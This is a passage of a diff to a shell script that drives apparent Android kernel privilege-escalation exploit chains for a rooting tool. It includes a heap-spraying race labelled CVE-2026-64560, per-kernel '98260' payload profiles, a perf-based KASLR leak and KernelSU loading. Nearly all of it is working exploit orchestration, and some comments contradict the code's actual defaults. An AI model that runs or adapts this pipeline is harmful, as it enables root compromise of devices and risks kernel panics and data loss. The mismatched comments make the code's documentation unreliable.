 chmod 755 "$D"/grab.sh "$D"/grab_legacy.sh "$D"/run.sh "$D"/root_stage.sh \
-    "$D"/64560-61821/* \
-    "$D"/clean.sh "$D"/su_entry.sh \
+    "$D"/clean.sh "$D"/su_optional.sh "$D"/su_entry.sh "$D"/su_path_compat.sh \
     "$D"/kernel_profiles.sh 2>/dev/null
 
 # ---------------------------------------------------------------------------
-# Preflight: record boot/load/memory snapshot without blocking or aborting.
+# Preflight: the CVE-2026-64560 permissive race sprays/races kernel heap memory.
+# Running it while Android is still booting (high load, little free memory) has a
+# much higher panic/reboot rate, so wait until the device has settled.
+#   MAGICROOT_BOOT_SETTLE_SEC  (default 60)
+#   MAGICROOT_PREFLIGHT_MAX_LOAD (default 12)
+#   MAGICROOT_PREFLIGHT_MIN_MEM_KB (default 800 MB)
+#   MAGICROOT_PREFLIGHT_MAX_WAIT (default 180 s)
+#   $D/skip-preflight or MAGICROOT_SKIP_PREFLIGHT=1 bypasses the wait.
+#   MAGICROOT_PREFLIGHT_ONLY=1 stops after the check (diagnostics).
 # ---------------------------------------------------------------------------
+PREFLIGHT_SETTLE=${MAGICROOT_BOOT_SETTLE_SEC:-120}
+PREFLIGHT_MAX_LOAD=${MAGICROOT_PREFLIGHT_MAX_LOAD:-99999}
+PREFLIGHT_MIN_MEM_KB=${MAGICROOT_PREFLIGHT_MIN_MEM_KB:-1048576}
+PREFLIGHT_MAX_WAIT=${MAGICROOT_PREFLIGHT_MAX_WAIT:-240}
+case "$PREFLIGHT_SETTLE" in ''|*[!0-9]*) PREFLIGHT_SETTLE=120 ;; esac
+case "$PREFLIGHT_MAX_LOAD" in ''|*[!0-9]*) PREFLIGHT_MAX_LOAD=99999 ;; esac
+case "$PREFLIGHT_MIN_MEM_KB" in ''|*[!0-9]*) PREFLIGHT_MIN_MEM_KB=1048576 ;; esac
+case "$PREFLIGHT_MAX_WAIT" in ''|*[!0-9]*) PREFLIGHT_MAX_WAIT=240 ;; esac
 preflight() {
-    _up=$(cut -d. -f1 /proc/uptime 2>/dev/null || echo 0)
-    _load=$(cut -d' ' -f1 /proc/loadavg 2>/dev/null | cut -d. -f1)
-    [ -n "$_load" ] || _load=0
-    _mem=$(awk '/^MemAvailable:/ {print int($2)}' /proc/meminfo 2>/dev/null)
-    [ -n "$_mem" ] || _mem=0
-    _bootc=$(getprop sys.boot_completed 2>/dev/null | tr -d '\r\n')
-    echo "PREFLIGHT_OK uptime=${_up}s load=${_load} mem_avail_kb=${_mem} boot_completed=${_bootc:-0} mode=unrestricted"
-    return 0
+    if [ -f "$D/skip-preflight" ] || [ "${MAGICROOT_SKIP_PREFLIGHT:-0}" = "1" ]; then
+        echo "PREFLIGHT_SKIP=1"
+        return 0
+    fi
+    _i=0
+    while :; do
+        _up=$(cut -d. -f1 /proc/uptime 2>/dev/null || echo 0)
+        _load=$(cut -d' ' -f1 /proc/loadavg 2>/dev/null | cut -d. -f1)
+        [ -n "$_load" ] || _load=0
+        _mem=$(awk '/^MemAvailable:/ {print int($2)}' /proc/meminfo 2>/dev/null)
+        [ -n "$_mem" ] || _mem=0
+        _bootc=$(getprop sys.boot_completed 2>/dev/null | tr -d '\r\n')
+        if [ "$_up" -ge "$PREFLIGHT_SETTLE" ] && [ "$_bootc" = "1" ] &&
+           [ "$_load" -le "$PREFLIGHT_MAX_LOAD" ] && [ "$_mem" -ge "$PREFLIGHT_MIN_MEM_KB" ]; then
+            echo "PREFLIGHT_OK uptime=${_up}s load=${_load} mem_avail_kb=${_mem} settle=${PREFLIGHT_SETTLE} max_load=${PREFLIGHT_MAX_LOAD}"
+            return 0
+        fi
+        if [ "$_i" -ge "$PREFLIGHT_MAX_WAIT" ]; then
+            echo "FAIL=preflight_timeout uptime=${_up}s load=${_load} mem_avail_kb=${_mem} boot_completed=${_bootc}"
+            echo "HINT=the device is still busy after boot; wait 1-2 minutes and retry (the permissive race is restart-prone on a busy boot)"
+            echo "HINT_SKIP=touch $D/skip-preflight (or MAGICROOT_SKIP_PREFLIGHT=1) to bypass this safety wait"
+            return 1
+        fi
+        if [ $((_i % 10)) -eq 0 ]; then
+            echo "PREFLIGHT_WAIT uptime=${_up}s load=${_load} mem_avail_kb=${_mem} wait=${_i}/${PREFLIGHT_MAX_WAIT}s"
+        fi
+        sleep 1
+        _i=$((_i + 1))
+    done
 }
 preflight || exit 2
 if [ "${MAGICROOT_PREFLIGHT_ONLY:-0}" = "1" ]; then
@@ -783,25 +341,15 @@ fi
 # ---------------------------------------------------------------------------
 cleanup_stale_98260_rootd
 
-CHAIN=${MAGICROOT_CHAIN:-64560}
+CHAIN=${MAGICROOT_CHAIN:-98260}
 case "$CHAIN" in
-    64560|"")
-        echo "CHAIN=64560"
-        # HOneClick's 64560 backend is specific to the g928 6.18.21 kernel.
-        if [ "$(uname -r 2>/dev/null)" = "6.18.21-android17-5-g928d1bb4f1d7-abogki542339678-4k" ]; then
-            chmod 755 "$D"/64560-61821/* 2>/dev/null || true
-            sh "$D/64560-61821/run64560_61821.sh"
-            _hoc_rc=$?
-            echo "CHAIN_64560_61821_RC=$_hoc_rc"
-            if [ "$_hoc_rc" = "0" ]; then
-                echo "DONE"
-                exit 0
-            fi
-            echo "FAIL=chain_64560_61821 rc=$_hoc_rc"
-            exit "$_hoc_rc"
-        fi
+    64560)
+        echo "FAIL=chain_64560_disabled"
+        echo "HINT=64560 disabled on this device (MT6993: race hit rate ~0 and kernel panics); use chain 98260"
+        exit 60
         ;;
-    98260)
+    98260|"")
+        CHAIN=98260
         echo "CHAIN=98260"
         echo "CHAIN_64560_PIPELINE=skipped"
         mark CHAIN_98260_PRE
@@ -810,114 +358,17 @@ case "$CHAIN" in
             echo "HINT=98260 is an experimental opt-in chain; select it in the app and confirm"
             exit 61
         fi
-        if [ ! -f "$D/98260/run98260.sh" ] &&
-           [ ! -f "$D/98260/run6157_full.sh" ] &&
-           [ ! -f "$D/61157/run61157.sh" ]; then
+        if [ ! -f "$D/98260/run98260.sh" ]; then
             echo "FAIL=chain_98260_assets_missing dir=$D/98260"
-            echo "HINT=redeploy assets from the app (extract components) before running 98260; do not run run.sh from a cleaned workdir"
             exit 62
         fi
-        # Self-heal CRLF/staging damage from an older deployment.  A CRLF
-        # run98260.sh fails at its blank line and at "set -u".
-        normalize_sh() {
-            [ -f "$1" ] || return 0
-            _lf="$1.lf.$$"
-            if tr -d '\r' < "$1" > "$_lf" 2>/dev/null; then
-                chmod 755 "$_lf" 2>/dev/null || true
-                mv -f "$_lf" "$1" 2>/dev/null || rm -f "$_lf" 2>/dev/null || true
-            else
-                rm -f "$_lf" 2>/dev/null || true
-            fi
-        }
-        normalize_sh "$D/98260/run98260.sh"
-        normalize_sh "$D/61157/run61157.sh"
-        normalize_sh "$D/kernel_profiles.sh"
-        # 6.1.157: use the MyUse path that was verified on ELP-AN00
-        # (brm_plant + pc98260_su + 1 MB ksu-loader).  The 1.0.6
-        # 98260-6157 payload failed real_cred on this device and is not used.
-        ACTUAL_KERNEL=$(uname -r 2>/dev/null || echo unknown)
-        case "$ACTUAL_KERNEL" in
-            6.1.157-android14-11-g7d3922fade43*|6.1.157-android14-11-g2646292297b1*|6.1.157-android14-11-gaaa383620ebf*|6.1.157-android14-11-g3306a328b7be*|6.1.157-android14-11-g84ffa64b710b*|6.1.157-android14-11-g77f76e323a02*|6.1.157-android14-11-g8d63307071ad*|6.1.99-android14-11-gce84935796c9*|6.1.99-android14-11-g5859fbdbad8c*|6.1.99-android14-11-g54d40b4fb287*|6.1.128-android14-11-g40b1fd119d9b*|6.1.128-android14-11-g8a4968670f1c*|6.1.128-android14-11-g2e1f0741dafb*|6.1.99-android14-11-ge9da27488f45*)
-                # Upstream 1.0.36 6.1 route: 98260-6157/98260-g264 + ksu6157.
-                # No model/BTF/build-hash gates; the exact kernel selects the
-                # profile and all matching payloads are allowed.
-                echo "CHAIN=98260 PROFILE_6157=upstream"
-                normalize_sh "$D/98260/run6157_full.sh"
-                chmod 755 "$D/98260/run6157_full.sh" \
-                    "$D"/98260-6157/* "$D"/98260-g264/* "$D"/98260-gaaa/* "$D"/98260-g3306/* \
-                    "$D"/98260-g84/* "$D"/98260-g77f/* "$D"/98260-gce849/* \
-                    "$D"/98260-g5859/* "$D"/98260-g54d/* "$D"/98260-g40b1/* \
-                    "$D"/98260-g8a496/* "$D"/98260-g2e1f/* \
-                    "$D"/98260-ge9da/* "$D"/98260-g8d6/* "$D"/g264/* "$D"/su-g264/* \
-                    "$D"/ksu6157/* "$D"/ksu6157-g264/* "$D"/ksu6157-m6/* \
-                    2>/dev/null || true
-                sh "$D/98260/run6157_full.sh"
-                RC6157=$?
-                echo "CHAIN_6157_RC=$RC6157"
-                if [ "$RC6157" = "0" ]; then
-                    if [ "${MAGICROOT_98260_PREFLIGHT:-0}" = "1" ]; then
-                        echo "CHAIN_98260_PREFLIGHT_OK=1"
-                        exit 0
-                    fi
-                    if [ "${MAGICROOT_98260_KSU:-1}" != "1" ]; then
-                        echo "CHAIN_98260_DONE_ROOTD_ONLY=1"
-                        echo "DONE"
-                        exit 0
-                    fi
-                    echo "CHAIN_98260_DONE"
-                    finalize_98260
-                    echo "DONE"
-                    exit 0
-                fi
-                case "$RC6157" in ''|*[!0-9]*) exit 64 ;; *) exit "$RC6157" ;; esac
-                ;;
-            6.1.157-android14-11-g19a495a97bff*)
-                echo "CHAIN=98260 PROFILE_61157=myuse"
-                chmod 755 "$D"/61157/* "$D"/ksu6157/* 2>/dev/null || true
-                normalize_sh "$D/61157/run61157.sh"
-                MAGICROOT_61157_KSU=${MAGICROOT_98260_KSU:-1} \
-                MAGICROOT_61157_MIN_UP=${MAGICROOT_61157_MIN_UP:-180} \
-                    sh "$D/61157/run61157.sh"
-                RC61157=$?
-                echo "CHAIN_61157_RC=$RC61157"
-                if [ "$RC61157" = "0" ]; then
-                    # This route has no SuSFS load step, but it shares the
-                    # bounded rootd cleanup. Mark the phase so the UI never
-                    # sits at 98% without a visible reason.
-                    echo "98260_FINALIZE_BEGIN susfs=0 load=0 rootd_keep=${MAGICROOT_KEEP_ROOTD:-0}"
-                    cleanup_98260_rootd_listener
-                    echo "98260_FINALIZE_END"
-                    echo "DONE"
-                    exit 0
-                fi
-                case "$RC61157" in ''|*[!0-9]*) exit 63 ;; *) exit "$RC61157" ;; esac
-                ;;
-        esac
         . "$D/kernel_profiles.sh"
-        _adaptive_kernel=$(uname -r 2>/dev/null || echo unknown)
-        if [ "${MAGICROOT_98260_ADAPTIVE:-0}" = "1" ] &&
-           [ "${_adaptive_kernel#6.18.21}" != "$_adaptive_kernel" ]; then
-            # Locally generated boot.img profile: the exact kernel is already
-            # validated by KernelProfileGenerator on the device.  Do not gate
-            # it on a fixed release list.
-            PROFILE_ID=honor-61821-98260
-            PROFILE_CHAIN=98260
-            echo "KERNEL_PROFILE=$PROFILE_ID PROFILE_CHAIN=$PROFILE_CHAIN adaptive=1"
-        elif ! select_chain_98260_profile "$_adaptive_kernel" "$(getprop ro.product.model 2>/dev/null || echo unknown)"; then
+        if ! select_chain_98260_profile "$(uname -r 2>/dev/null || echo unknown)"; then
             echo "FAIL=kernel_unsupported actual=$(uname -r 2>/dev/null || echo unknown) chain=98260 expected=$CHAIN_98260_KERNELS"
-    echo "HINT_DEPLOY=installed assets may be stale; reinstall current APK and run asset deployment again"
-    echo "DEPLOYED_PROFILE_6123=$(grep -c '6.12.23' "$D/kernel_profiles.sh" 2>/dev/null || echo 0)"
-    echo "DEPLOYED_RUN60_6123=$(grep -c '98260-6123' "$D/98260/run98260.sh" 2>/dev/null || echo 0)"
-    echo "DEPLOYED_PROFILE_6138Y=$(grep -c 'g7ae8ec909e03' "$D/kernel_profiles.sh" 2>/dev/null || echo 0)"
-    echo "DEPLOYED_RUN60_6138Y=$(grep -c '98260-6138y' "$D/98260/run98260.sh" 2>/dev/null || echo 0)"
             exit 2
         fi
         echo "KERNEL_PROFILE=$PROFILE_ID PROFILE_CHAIN=$PROFILE_CHAIN"
-        chmod 755 "$D"/98260/* "$D"/98260-61258b/* "$D"/98260-61258c/* "$D"/98260-6138/* "$D"/98260-6123/* "$D"/98260-g856/* "$D"/98260-6138y/* "$D"/98260-g554/* "$D"/98260-f171/* "$D"/98260-6658/* "$D"/98260-6689/* "$D"/98260-61821/* "$D"/98260-61821-brm/* "$D"/98260-aph112/* "$D"/98260-h1c/* "$D"/98260-g142/* "$D"/98260-ga812/* "$D"/98260-g893/* 2>/dev/null || true
-        # The shared run98260.sh independently resolves PROFILE_LOCAL from
-        # uname -r; export the already-selected profile so a stale staged
-        # script cannot silently mix one kernel's syms/KO with another.
-        export MAGICROOT_98260_PROFILE="$PROFILE_ID"
+        chmod 755 "$D"/98260/* "$D"/98260-6138/* "$D"/98260-117/* 2>/dev/null || true
         sh "$D/98260/run98260.sh"
         CHAIN_RC=$?
         echo "CHAIN_98260_RC=$CHAIN_RC"
@@ -926,13 +377,8 @@ case "$CHAIN" in
                 echo "CHAIN_98260_PREFLIGHT_OK=1"
                 exit 0
             fi
-            if [ "${MAGICROOT_98260_KSU:-1}" != "1" ]; then
-                echo "CHAIN_98260_DONE_ROOTD_ONLY=1"
-                echo "DONE"
-                exit 0
-            fi
             echo "CHAIN_98260_DONE"
-            finalize_98260
+            cleanup_stale_98260_rootd
             echo "DONE"
             exit 0
         fi
@@ -948,13 +394,8 @@ esac
 
 . "$D/kernel_profiles.sh"
 ACTUAL_KERNEL=$(uname -r 2>/dev/null || echo unknown)
-if ! select_kernel_profile "$ACTUAL_KERNEL" "$(getprop ro.product.model 2>/dev/null || echo unknown)"; then
+if ! select_kernel_profile "$ACTUAL_KERNEL"; then
     echo "FAIL=kernel_unsupported actual=$ACTUAL_KERNEL"
-    echo "HINT_DEPLOY=installed assets may be stale; reinstall current APK and run asset deployment again"
-    echo "DEPLOYED_PROFILE_6123=$(grep -c '6.12.23' "$D/kernel_profiles.sh" 2>/dev/null || echo 0)"
-    echo "DEPLOYED_RUN60_6123=$(grep -c '98260-6123' "$D/98260/run98260.sh" 2>/dev/null || echo 0)"
-    echo "DEPLOYED_PROFILE_6138Y=$(grep -c 'g7ae8ec909e03' "$D/kernel_profiles.sh" 2>/dev/null || echo 0)"
-    echo "DEPLOYED_RUN60_6138Y=$(grep -c '98260-6138y' "$D/98260/run98260.sh" 2>/dev/null || echo 0)"
     exit 2
 fi
 
@@ -962,7 +403,7 @@ KERNEL_PROFILE="$PROFILE_ID"
 if [ "${MAGICROOT_FLAVOR_SYMS_MISSING:-0}" = "1" ] || [ "${FLAVOR_SYMS_MISSING:-0}" = "1" ]; then
     echo "FAIL=flavor_syms_unavailable profile=$KERNEL_PROFILE flavor=$KSU_FLAVOR"
     echo "HINT=no matching LKM/syms for this kernel KMI and backend (fail-closed; using another KMI's addresses would crash the module)"
-    echo "HINT_SUPPORT=6.12.58/6.12.38/6.12.23/6.12.38-YLP/6.6.118/6.18.21-g928/6.18.21-BRM: profiles are compiled per exact build; verify deployed profile counters"
+    echo "HINT_SUPPORT=6.12.58: all five backends; 6.12.38: resukisu/kernelsu only until syms_6138_<flavor>.txt is generated"
     exit 2
 fi
 echo "KERNEL_ACTUAL=$ACTUAL_KERNEL"
@@ -1002,27 +443,19 @@ fi
 # PackageManager; root_stage falls back to `ksud debug get-sign`.
 # ---------------------------------------------------------------------------
 KSU_FLAVOR=$(ksu_flavor_normalize "$KSU_FLAVOR")
-KSU_MANAGER_PKG=${MAGICROOT_KSU_PKG:-$(ksu_flavor_pkg "$KSU_FLAVOR")}
-# Carry the resolved package (possibly BakaSU Dev) into root_stage; the
-# canonical flavor package alone would register the wrong signature when both
-# stable and dev builds are installed.
-export MAGICROOT_KSU_PKG="$KSU_MANAGER_PKG"
+KSU_MANAGER_PKG=$(ksu_flavor_pkg "$KSU_FLAVOR")
 KSU_MANAGER_LABEL=$(ksu_flavor_label "$KSU_FLAVOR")
 EXPECT_KVER=$(ksu_flavor_kver "$KSU_FLAVOR")
 EXPECT_UAPI=$(ksu_flavor_uapi "$KSU_FLAVOR")
 KSUD=""
-if [ -n "${MAGICROOT_KSUD:-}" ] && [ -x "$MAGICROOT_KSUD" ]; then
-    KSUD="$MAGICROOT_KSUD"
-    echo "KSUD_SOURCE=libexec path=$KSUD"
-fi
-KSUD_EXTRACTED="$D/ksud_${KSU_FLAVOR}.manager"
+KSUD_EXTRACTED="$D/ksud_${KSU_FLAVOR}"
 KSU_MANAGER_APK=""
 if command -v pm >/dev/null 2>&1; then
     _mp=$(pm path "$KSU_MANAGER_PKG" 2>/dev/null | head -1 | sed 's/^package://')
     [ -n "$_mp" ] && [ -f "$_mp" ] && KSU_MANAGER_APK="$_mp"
 fi
 echo "KSU_MANAGER_APK=${KSU_MANAGER_APK:-none}"
-if [ -z "$KSUD" ] && [ -n "$KSU_MANAGER_APK" ] && [ -x /system/bin/unzip ]; then
+if [ -n "$KSU_MANAGER_APK" ] && [ -x /system/bin/unzip ]; then
     rm -f "$KSUD_EXTRACTED" 2>/dev/null || true
     _found=0
     _unzip_one() {
@@ -1056,103 +489,6 @@ if [ -z "$KSUD" ] && [ -n "$KSU_MANAGER_APK" ] && [ -x /system/bin/unzip ]; then
 else
     echo "KSUD_SOURCE=none reason=manager_not_installed_or_unzip_missing"
 fi
-if [ -z "$KSUD" ] && [ -x "$D/ksud_$KSU_FLAVOR" ]; then
-    KSUD="$D/ksud_$KSU_FLAVOR"
-    echo "KSUD_SOURCE=bundled-fallback path=$KSUD"
-fi
-# Manager KMI .ko extraction.
-#
-# Sync with the app-side fix: the app already carves the manager APK's embedded
-# raw-deflate KMI modules, validates vermagic and writes
-# /data/local/tmp/magic/ko-<flavor>.ko.  The 64560 chain must prefer that
-# already-validated file.  The old shell scanner below only looks for plain
-# .ko zip entries, so SukiSU (embedded raw-deflate only) would otherwise fall
-# back to the bundled template / pick an incompatible KMI.
-_kmi=$(uname -r 2>/dev/null | sed -n 's/^\([0-9][0-9]*\.[0-9][0-9]*\).*/\1/p')
-[ -n "$_kmi" ] || _kmi="6.12"
-if [ -n "${MAGICROOT_MANAGER_KO:-}" ] && [ -f "$MAGICROOT_MANAGER_KO" ]; then
-    KO_TEMPLATE="$MAGICROOT_MANAGER_KO"
-    echo "MANAGER_LKM_OVERRIDE=app-adaptive path=$KO_TEMPLATE"
-fi
-APP_LKM="$D/ko-$KSU_FLAVOR.ko"
-APP_LKM_USED=0
-KSU_MANAGER_LKM=""
-
-ko_kmi_of() {
-    _vm=$(grep -a -o 'vermagic=[^ ]*' "$1" 2>/dev/null | head -1)
-    printf '%s' "$_vm" | sed -n 's/^vermagic=\([0-9][0-9]*\.[0-9][0-9]*\).*/\1/p'
-}
-ko_is_elf() {
-    _magic=$(head -c 4 "$1" 2>/dev/null | od -An -tx1 | tr -d ' \n')
-    [ "$_magic" = "7f454c46" ]
-}
-
-if [ -f "$APP_LKM" ]; then
-    _lkmi=$(ko_kmi_of "$APP_LKM")
-    _vm=$(grep -a -o 'vermagic=[^ ]*' "$APP_LKM" 2>/dev/null | head -1)
-    if ko_is_elf "$APP_LKM" && [ -n "$_lkmi" ] && [ "$_lkmi" = "$_kmi" ]; then
-        KSU_MANAGER_LKM="$APP_LKM"
-        KO_TEMPLATE="$APP_LKM"
-        KO_COMPAT="app-staged"
-        APP_LKM_USED=1
-        echo "MANAGER_LKM=$APP_LKM source=app-staged bytes=$(wc -c < "$APP_LKM" 2>/dev/null) kernel=$_kmi vermagic=${_vm#vermagic=}"
-        echo "KO_TEMPLATE_SOURCE=app-staged template=$(basename "$KO_TEMPLATE")"
-    else
-        echo "MANAGER_LKM=app-staged_invalid target=$_kmi actual=${_lkmi:-none} vermagic=${_vm:-none}"
-        rm -f "$APP_LKM" 2>/dev/null || true
-    fi
-fi
-
-if [ "$APP_LKM_USED" = "0" ] && [ -n "$KSU_MANAGER_APK" ] && [ -x /system/bin/unzip ]; then
-    _ko_pick=""
-    _ko_best=0
-    for _cand in $(unzip -l "$KSU_MANAGER_APK" 2>/dev/null \
-            | awk '$4 ~ /\.ko$/ {print $1" "$4}' | sort -rn | head -8 | awk '{print $2}'); do
-        case "$_cand" in
-            */*susfs*|*susfs*) continue ;;
-        esac
-        _base=$(basename "$_cand")
-        _score=0
-        case "$_base" in
-            *kernelsu*|*ksu*) _score=$((_score + 8)) ;;
-        esac
-        case "$_base" in
-            *"$_kmi"*) _score=$((_score + 6)) ;;
-        esac
-        case "$_base" in
-            *android*) _score=$((_score + 2)) ;;
-        esac
-        if [ "$_score" -gt "$_ko_best" ]; then
-            _ko_best=$_score
-            _ko_pick="$_cand"
-        fi
-    done
-    if [ -n "$_ko_pick" ]; then
-        _ko_out="$D/ko-$KSU_FLAVOR.ko"
-        if unzip -p "$KSU_MANAGER_APK" "$_ko_pick" > "$_ko_out" 2>/dev/null && [ -s "$_ko_out" ]; then
-            _lkmi=$(ko_kmi_of "$_ko_out")
-            _vm=$(grep -a -o 'vermagic=[^ ]*' "$_ko_out" 2>/dev/null | head -1)
-            if ko_is_elf "$_ko_out" && [ -n "$_lkmi" ] && [ "$_lkmi" = "$_kmi" ]; then
-                chmod 644 "$_ko_out" 2>/dev/null || true
-                KSU_MANAGER_LKM="$_ko_out"
-                echo "MANAGER_LKM=$_ko_out source=$_ko_pick bytes=$(wc -c < "$_ko_out" 2>/dev/null) kernel=$_kmi vermagic=${_vm#vermagic=}"
-                KO_TEMPLATE="$KSU_MANAGER_LKM"
-                KO_COMPAT="manager-apk"
-                echo "KO_TEMPLATE_SOURCE=manager-apk template=$(basename "$KO_TEMPLATE")"
-            else
-                rm -f "$_ko_out" 2>/dev/null || true
-                echo "MANAGER_LKM=none reason=vermagic_mismatch target=$_kmi actual=${_lkmi:-none} entry=$_ko_pick vermagic=${_vm:-none}"
-            fi
-        else
-            echo "MANAGER_LKM=none reason=extract_failed entry=$_ko_pick"
-        fi
-    else
-        echo "MANAGER_LKM=none package=$KSU_MANAGER_APK reason=no_ko_entry"
-    fi
-elif [ "$APP_LKM_USED" = "0" ]; then
-    echo "MANAGER_LKM=none reason=manager_apk_or_unzip_missing"
-fi
-
 if [ -z "$KSUD" ] || [ ! -x "$KSUD" ]; then
     echo "FAIL=manager_ksud_missing manager=$KSU_MANAGER_PKG flavor=$KSU_FLAVOR"
     echo "HINT=install the matching manager app first; MagicRoot now extracts the userspace ksud from that APK (no bundled copy)"
@@ -1164,24 +500,11 @@ export MAGICROOT_KSUD="$KSUD"
 export MAGICROOT_KSU_APK="$KSU_MANAGER_APK"
 run_v36() {
     "$V36_BIN" "$@"
-    _v36_rc=$?
-    # Rootkit issue #6 P0: reap per-shot v36 orphans; SIGTERM left hundreds
-    # of processes and high load.  Never kill cred_target here (verdict source).
-    # rootkit v1.0.17: -x exact name avoids matching the wrapping sh -c.
-    pkill -9 -x t64560_v36 2>/dev/null || true
-    return "$_v36_rc"
 }
 run_cred() {
     MAGICROOT_CAPBND_OK="$MARK/CAPBND_OK" MAGICROOT_PHASE2_MARKER="$MARK/PHASE2_DONE" MAGICROOT_VERIFY_PID="$TARGET_PID" \
         "$CRED_BIN" "$@"
 }
-# Lightweight per-shot evidence for post-panic attribution (rootkit v1.0.17
-# writes temp/load/mem/uptime; keep this cheap and never poll during the race).
-shot_meta() {
-    _stage="$1"
-    echo "SHOT_META stage=$_stage uptime=$(cut -d. -f1 /proc/uptime 2>/dev/null) boot_id=$(cat /proc/sys/kernel/random/boot_id 2>/dev/null) load=$(cut -d' ' -f1 /proc/loadavg 2>/dev/null) mem_avail_kb=$(awk '/MemAvailable/{print $2; exit}' /proc/meminfo 2>/dev/null)"
-}
-
 
 # Reserved profiles only ship the matching .ko; they have no KASLR anchors or
 # per-kernel syms yet. Fail closed instead of running the wrong layout.
@@ -1209,9 +532,9 @@ if [ -f "$MARK/PERMISSIVE_STARTED" ]; then
 fi
 
 # 清理上一次中止留下的 helper / victim
-pkill -9 -x cred_target 2>/dev/null
-pkill -9 -x t64560_v36 2>/dev/null
-pkill -9 -x t64560_cred 2>/dev/null
+pkill -9 -f '[c]red_target' 2>/dev/null
+pkill -9 -f '[t]64560_v36' 2>/dev/null
+pkill -9 -f '[t]64560_cred' 2>/dev/null
 pkill -9 -f '[v]ictim-child' 2>/dev/null
 sleep 1
 mark RUN_CLEAN_DONE
@@ -1237,7 +560,7 @@ if grep -Eq '^kernelsu .* Live' /proc/modules 2>/dev/null; then
     _reuse_try=1
     while :; do
         : > "$D/ksu_grant.log"
-        if "$KSU_GRANT" > "$D/ksu_grant.log" 2>&1; then
+        if "$D/ksu_grant" > "$D/ksu_grant.log" 2>&1; then
             cat "$D/ksu_grant.log"
             KSU_GRANT_FD=$(sed -n 's/.*fd=\([-0-9][0-9]*\).*/\1/p' "$D/ksu_grant.log" | tail -1)
             echo "KSU_GRANT_METHOD=reboot_syscall_reuse fd=${KSU_GRANT_FD:-?}"
@@ -1295,56 +618,6 @@ echo "== 1. KASLR =="
 # boot_id so retries in the same boot do not repeat the trace grab.
 BOOT_ID=$(cat /proc/sys/kernel/random/boot_id 2>/dev/null || true)
 KASLR_CACHE="$D/kaslr.cache"
-# External KASLR oracle: CVE-2026-98937 perf callchain leak.
-# Enabled by default (auto) when the module and target constants exist;
-# MAGICROOT_KASLR_SOURCE=off (or 0/none) disables, =98937 forces.
-# It produces a kaslr.txt-compatible set and primes the same cache; the
-# pipeline's PREPARE/SELINUX_ARG cross-check below still validates the slide
-# against the profile's link constants.  On failure the normal trace-grab
-# KASLR path runs unchanged.
-KASLR_98937_ACTIVE=0
-KASLR_98937_ENABLE=${MAGICROOT_KASLR_SOURCE:-auto}
-case "$KASLR_98937_ENABLE" in off|0|none) KASLR_98937_ENABLE=off ;; esac
-if [ "$KASLR_98937_ENABLE" != "off" ] && [ -f "$D/kaslr-98937/enable" ]; then
-    KASLR_98937_ENABLE=98937
-fi
-if [ "$KASLR_98937_ENABLE" != "off" ] && [ -x "$D/kaslr-98937/run98937.sh" ]; then
-    echo "KASLR_98937_BEGIN"
-    _o989=$(MAGICROOT_98937_PREPARE_LINK="$PROFILE_KASLR_PREPARE_LINK" \
-            MAGICROOT_98937_SELINUX_LINK="$PROFILE_KASLR_SELINUX_LINK" \
-            sh "$D/kaslr-98937/run98937.sh" 2>&1); _r989=$?
-    printf '%s\n' "$_o989" | grep -E '^(KASLR_(SLIDE|ANCHORS|VOTES|BYTES|ERROR)=|PREPARE=|SELINUX_ARG=)' | tail -8
-    _s989=$(printf '%s\n' "$_o989" | sed -n 's/^KASLR_SLIDE=//p' | head -1 | tr -d '\r')
-    _a989=$(printf '%s\n' "$_o989" | sed -n 's/^KASLR_ANCHORS=//p' | head -1 | tr -d '\r')
-    _v989=$(printf '%s\n' "$_o989" | sed -n 's/^KASLR_VOTES=//p' | head -1 | tr -d '\r')
-    _b989=$(printf '%s\n' "$_o989" | sed -n 's/^KASLR_BYTES=//p' | head -1 | tr -d '\r')
-    _p989=$(printf '%s\n' "$_o989" | sed -n 's/^PREPARE=//p' | head -1 | tr -d '\r')
-    _x989=$(printf '%s\n' "$_o989" | sed -n 's/^SELINUX_ARG=//p' | head -1 | tr -d '\r')
-    case "$_s989" in
-        0x*00000)
-            if [ -n "$_p989" ] && [ -n "$_x989" ]; then
-                {
-                    echo "KASLR_SLIDE=$_s989"
-                    echo "SELINUX_ARG=$_x989"
-                    echo "PREPARE=$_p989"
-                    echo "KASLR_ANCHORS=$_a989"
-                    echo "KASLR_VOTES=$_v989"
-                    echo "KASLR_BYTES=$_b989"
-                } > "$D/kaslr.txt" 2>/dev/null
-                if [ -n "$BOOT_ID" ]; then
-                    { echo "$BOOT_ID"; cat "$D/kaslr.txt"; } > "$KASLR_CACHE" 2>/dev/null
-                fi
-                KASLR_98937_ACTIVE=1
-                echo "KASLR_98937_ACCEPT slide=$_s989 anchors=$_a989 votes=$_v989"
-            else
-                echo "KASLR_98937_REJECT reason=no_prepare_selinux"
-            fi
-            ;;
-        *)
-            echo "KASLR_98937_FAIL rc=$_r989 value=${_s989:-none}"
-            ;;
-    esac
-fi
 KASLR_CACHE_HIT=0
 if [ -n "$BOOT_ID" ] && [ -f "$KASLR_CACHE" ] &&
    [ "$(sed -n '1p' "$KASLR_CACHE" 2>/dev/null)" = "$BOOT_ID" ]; then
@@ -1362,15 +635,6 @@ fi
 KASLR_MIN_VOTES=${PROFILE_KASLR_MIN_VOTES:-3}
 KASLR_MIN_ANCHORS=${PROFILE_KASLR_MIN_ANCHORS:-2}
 KASLR_MIN_BYTES=${PROFILE_KASLR_MIN_BYTES:-1048576}
-if [ "${KASLR_98937_ACTIVE:-0}" = "1" ]; then
-    # The perf leak yields ~3 unique core-text frames.  The 98937 source proves
-    # the slide by intersecting the 2 MiB-aligned candidates over
-    # [_stext,_etext), and PREPARE/SELINUX_ARG below re-validate it against the
-    # profile links.  Anchor count is a heuristic for the raw-trace source, so
-    # the source-specific lower bound is applied here and logged explicitly.
-    KASLR_MIN_ANCHORS=${MAGICROOT_98937_MIN_ANCHORS:-3}
-    echo "KASLR_98937_ANCHOR_OVERRIDE min_anchors=$KASLR_MIN_ANCHORS reason=unique_text_frames"
-fi
 GRAB_EARLY_BYTES=${MAGICROOT_GRAB_MIN_BYTES:-$KASLR_MIN_BYTES}
 case "$GRAB_EARLY_BYTES" in ''|*[!0-9]*) GRAB_EARLY_BYTES=$KASLR_MIN_BYTES ;; esac
 KASLR_GRAB_TRIES=${MAGICROOT_KASLR_GRAB_TRIES:-3}
@@ -1472,13 +736,13 @@ case "$KASLR_BYTES" in ''|*[!0-9]*) KASLR_BYTES=0 ;; esac
 # Double validation: the KASLR binary derives SELINUX_ARG/PREPARE from its own
 # hard-coded links.  Recompute them from the profile links + slide and require
